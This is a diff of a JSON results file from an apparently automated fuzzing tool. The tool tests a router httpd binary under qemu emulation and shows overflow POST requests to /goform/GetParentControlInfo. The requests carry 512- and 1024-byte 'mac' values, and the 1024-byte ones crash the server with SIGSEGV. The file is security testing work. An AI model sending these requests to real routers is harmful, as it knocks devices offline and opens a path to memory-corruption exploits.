@@ -1,7 +1,7 @@
 {
   "counts": {
-    "crash": 0,
-    "no-crash": 4,
+    "crash": 2,
+    "no-crash": 6,
     "no-listener": 0,
     "not-run": 0,
     "env-broken": 0,
@@ -9,19 +9,19 @@
   },
   "verdicts": {
     "dynamic_confirmed": 0,
-    "dynamic_crash": 0,
+    "dynamic_crash": 2,
     "dynamic_unverified": 0,
-    "dynamic_no_crash": 2
+    "dynamic_no_crash": 0
   },
   "chains": 2,
-  "positive": 0,
+  "positive": 2,
   "control": {
     "status": "no-crash",
     "exit": null,
     "signal": "",
     "elapsed": 0.6,
-    "resp": "HTTP/1.0 302 Redirect\r\n",
-    "resp_len": 23,
+    "resp": "HTTP/1.0 302 Redirect\r\nServer: Http Server\r\nDate: Sat Dec 19 11:45:38 2026\r\nPragma: no-cache\r\nCache-Control: no-cache\r\nContent-Type: text/html\r\nLocation: http://192.168.0.1/main.html\r\n\r\n<html><head></head><body>\r\n        This document has moved to a new <a href=\"http://192.168.0.1/main.html\">locatio",
+    "resp_len": 401,
     "runtime": "chroot+qemu-mipsel",
     "stderr": ""
   },
@@ -39,7 +39,7 @@
       "sink": "strcpy",
       "sink_category": "bof",
       "via": "Var",
-      "verdict": "dynamic_no_crash",
+      "verdict": "dynamic_crash",
       "rows": [
         {
           "req": {
@@ -66,7 +66,7 @@
             "status": "no-crash",
             "exit": null,
             "signal": "",
-            "elapsed": 0.6,
+            "elapsed": 4.3,
             "resp": "HTTP/1.1 200 OK\nContent-type: text/plain; charset=utf-8\nPragma: no-cache\nCache-Control: no-cache\n\n",
             "resp_len": 98,
             "runtime": "chroot+qemu-mipsel",
@@ -99,10 +99,74 @@
             "exit": null,
             "signal": "",
             "elapsed": 0.6,
+            "resp": "HTTP/1.1 200 OK\nContent-type: text/plain; charset=utf-8\nPragma: no-cache\nCache-Control: no-cache\n\n{\"mac\":\"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "resp_len": 308,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "GetParentControlInfo",
+            "sink": "strcpy",
+            "sink_category": "bof",
+            "param": "mac",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/GetParentControlInfo",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "516",
+              "Connection": "close"
+            },
+            "body": "mac=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "mac 塞 512 字节 数据"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 0.6,
             "resp": "HTTP/1.1 200 OK\nContent-type: text/plain; charset=utf-8\nPragma: no-cache\nCache-Control: no-cache\n\n",
             "resp_len": 98,
             "runtime": "chroot+qemu-mipsel",
             "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "GetParentControlInfo",
+            "sink": "strcpy",
+            "sink_category": "bof",
+            "param": "mac",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/GetParentControlInfo",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "1028",
+              "Connection": "close"
+            },
+            "body": "mac=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "mac 塞 1024 字节 数据"
+          },
+          "result": {
+            "status": "crash",
+            "exit": -11,
+            "signal": "SIGSEGV",
+            "elapsed": 0.3,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": "webs: Listening for HTTP requests at address 192.168.0.1\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\n/bin/sh: can't create /proc/sys/net/ipv4/tcp_timestamps: nonexistent directory\nconnect: No such fi"
           }
         }
       ]
@@ -117,7 +181,7 @@
       "sink": "sscanf",
       "sink_category": "bof",
       "via": "s",
-      "verdict": "dynamic_no_crash",
+      "verdict": "dynamic_crash",
       "rows": [
         {
           "req": {
@@ -144,7 +208,7 @@
             "status": "no-crash",
             "exit": null,
             "signal": "",
-            "elapsed": 2.7,
+            "elapsed": 0.6,
             "resp": "HTTP/1.1 200 OK\nContent-type: text/plain; charset=utf-8\nPragma: no-cache\nCache-Control: no-cache\n\n",
             "resp_len": 98,
             "runtime": "chroot+qemu-mipsel",
@@ -176,11 +240,75 @@
             "status": "no-crash",
             "exit": null,
             "signal": "",
+            "elapsed": 0.7,
+            "resp": "HTTP/1.1 200 OK\nContent-type: text/plain; charset=utf-8\nPragma: no-cache\nCache-Control: no-cache\n\n",
+            "resp_len": 98,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "GetParentControlInfo",
+            "sink": "sscanf",
+            "sink_category": "bof",
+            "param": "mac",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/GetParentControlInfo",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "516",
+              "Connection": "close"
+            },
+            "body": "mac=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "mac 塞 512 字节 数据"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
             "elapsed": 0.6,
             "resp": "HTTP/1.1 200 OK\nContent-type: text/plain; charset=utf-8\nPragma: no-cache\nCache-Control: no-cache\n\n",
             "resp_len": 98,
             "runtime": "chroot+qemu-mipsel",
             "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "GetParentControlInfo",
+            "sink": "sscanf",
+            "sink_category": "bof",
+            "param": "mac",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/GetParentControlInfo",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "1028",
+              "Connection": "close"
+            },
+            "body": "mac=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "mac 塞 1024 字节 数据"
+          },
+          "result": {
+            "status": "crash",
+            "exit": -11,
+            "signal": "SIGSEGV",
+            "elapsed": 0.3,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": "webs: Listening for HTTP requests at address 192.168.0.1\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\nconnect: No such file or directory\n/bin/sh: can't create /proc/sys/net/ipv4/tcp_timestamps: nonexistent directory\nconnect: No such fi"
           }
         }
       ]
@@ -194,8 +322,8 @@
     "binary_sha256": "6887f4676af57e8eb74d289d4e1e3d256a615d3ff03bd6bc25b8fa765eb98af7",
     "port": 80,
     "dry_run": false,
-    "max_payloads": 2,
-    "timeout": 3.0,
+    "max_payloads": 6,
+    "timeout": 4.0,
     "cmd": null,
     "check": null,
     "one_shot": true,
@@ -204,6 +332,6 @@
     "host": "192.168.0.1",
     "bootstrap_path": "/main.html"
   },
-  "generated_at": 1797680396.7233615,
+  "generated_at": 1797680756.5615413,
   "binary": "/home/vboxuser/ac20-rootfs-test-20261104/bin/httpd"
 }
